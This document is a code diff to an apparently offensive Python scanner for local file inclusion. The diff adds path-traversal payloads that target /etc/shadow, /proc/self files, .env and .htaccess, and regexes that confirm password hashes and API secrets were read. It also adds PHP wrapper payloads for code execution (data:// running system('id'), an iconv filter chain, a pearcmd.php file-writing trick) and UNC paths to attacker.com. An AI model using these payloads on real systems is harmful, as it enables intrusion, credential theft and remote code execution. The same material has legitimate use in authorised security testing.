@@ -61,6 +61,11 @@ LINUX_FILE_CHECKS = {
         re.compile(r'www-data:', re.M),
         re.compile(r'nobody:.*:65534:', re.M),
     ],
+    "/etc/shadow": [
+        # FIX: shadow format is user:$hash:days:... NOT passwd format
+        re.compile(r'root:\$[0-9a-z]+\$', re.M | re.I),
+        re.compile(r':\d{5,}:0:\d{4,}:', re.M),
+    ],
     "/etc/hosts": [
         re.compile(r'127\.0\.0\.1\s+localhost', re.M),
         re.compile(r'::1\s+localhost', re.M),
@@ -73,9 +78,22 @@ LINUX_FILE_CHECKS = {
     "/proc/version": [
         re.compile(r'Linux version \d+\.\d+', re.M),
     ],
+    "/proc/self/cmdline": [
+        re.compile(r'(?:php|python|node|java|ruby|apache|nginx|httpd)', re.I),
+    ],
+    "/proc/self/maps": [
+        re.compile(r'[0-9a-f]+-[0-9a-f]+\s+r', re.M),
+    ],
+    "/proc/self/cwd": [],  # Any non-error response is interesting
     "/etc/os-release": [
         re.compile(r'NAME="?(?:Ubuntu|Debian|CentOS|Fedora|Alpine)', re.I | re.M),
         re.compile(r'VERSION_ID=', re.M),
+    ],
+    "/.htaccess": [
+        re.compile(r'(?:RewriteEngine|RewriteRule|RewriteCond|AuthType|Require)', re.I | re.M),
+    ],
+    "/.env": [
+        re.compile(r'(?:DB_PASSWORD|APP_KEY|SECRET_KEY|API_KEY|DATABASE_URL)\s*=', re.M),
     ],
 }
 
@@ -110,6 +128,11 @@ LINUX_TRAVERSAL = [
     ("../../../etc/hosts", "/etc/hosts"),
     ("../../../proc/self/environ", "/proc/self/environ"),
     ("../../../proc/version", "/proc/version"),
+    ("../../../proc/self/cmdline", "/proc/self/cmdline"),
+    ("../../../proc/self/maps", "/proc/self/maps"),
+    ("../../../etc/shadow", "/etc/shadow"),
+    ("../../../.htaccess", "/.htaccess"),
+    ("../../../.env", "/.env"),
 ]
 
 # Classic traversal payloads (Windows)
@@ -164,6 +187,14 @@ PHP_WRAPPER_PAYLOADS = [
     # data:// — code execution
     ("data://text/plain;base64,PD9waHAgc3lzdGVtKCdpZCcpOyA/Pg==", "php_data", None),  # <?php system('id'); ?>
     ("data://text/plain,<?php echo 'LFI_CONFIRMED'; ?>", "php_data", None),
+    # php://filter chain RCE (2024-2025 technique — chain iconv filters)
+    ("php://filter/convert.iconv.UTF8.CSISO2022KR|convert.base64-encode|convert.iconv.UTF8.UTF7|convert.base64-decode/resource=/etc/passwd", "php_filter", "/etc/passwd"),
+    # pearcmd.php exploitation (common LFI-to-RCE via PEAR)
+    ("/usr/local/lib/php/pearcmd.php&+config-create+/&/<?php+echo+'LFI_CONFIRMED';?>+/tmp/lfi.php", "php_pear", None),
+    ("../../../usr/local/lib/php/pearcmd.php", "php_pear", None),
+    # Windows UNC paths
+    ("\\\\attacker.com\\share\\evil.php", "unc_path", None),
+    ("//attacker.com/share/evil.php", "unc_path", None),
 ]
 
 # WAF-specific bypass payloads
@@ -233,7 +264,7 @@ for _p in _extended_paths:
     if '/etc/passwd' in _p:
         DIRECT_FILE_PAYLOADS.append((_p, '/etc/passwd'))
     elif '/etc/shadow' in _p:
-        DIRECT_FILE_PAYLOADS.append((_p, '/etc/passwd'))  # shadow format similar
+        DIRECT_FILE_PAYLOADS.append((_p, '/etc/shadow'))  # FIX: use shadow-specific validation
     elif '/win.ini' in _p.lower() or '/boot.ini' in _p.lower():
         DIRECT_FILE_PAYLOADS.append((_p, 'C:\\Windows\\win.ini'))
     elif '/etc/hosts' in _p:
@@ -474,8 +505,10 @@ class LFIScanner:
             test_url = self._inject_param(url, param, params, payload)
             async with session.get(test_url, ssl=False,
                                   timeout=aiohttp.ClientTimeout(total=self.timeout),
-                                  allow_redirects=True) as resp:
-                body = await resp.text(errors='replace')
+                                  allow_redirects=False) as resp:
+                # FIX: limit body read to 200KB to avoid OOM
+                raw = await resp.content.read(200_000)
+                body = raw.decode('utf-8', errors='replace')
                 status = resp.status
 
             if status >= 400:
@@ -613,6 +646,36 @@ class LFIScanner:
                             confidence=0.95,
                             severity="critical",
                         )
+
+            # pearcmd.php exploitation
+            elif wrapper_type == "php_pear":
+                if 'LFI_CONFIRMED' in body or re.search(r'PEAR|pear\.php\.net', body, re.I):
+                    return LFIResult(
+                        url=url,
+                        parameter=param,
+                        vulnerable=True,
+                        lfi_type="php_pear",
+                        payload_used=payload,
+                        evidence=f"pearcmd.php LFI-to-RCE: {body[:150]}",
+                        confidence=0.90,
+                        severity="critical",
+                    )
+
+            # UNC path inclusion (Windows)
+            elif wrapper_type == "unc_path":
+                # Any non-error response to UNC path is suspicious
+                if status == 200 and len(body) > 100:
+                    return LFIResult(
+                        url=url,
+                        parameter=param,
+                        vulnerable=True,
+                        lfi_type="unc_path",
+                        payload_used=payload,
+                        evidence=f"UNC path inclusion response: {body[:100]}",
+                        os_detected="windows",
+                        confidence=0.60,
+                        severity="critical",
+                    )
 
             # data:// — look for our marker
             elif wrapper_type == "php_data":
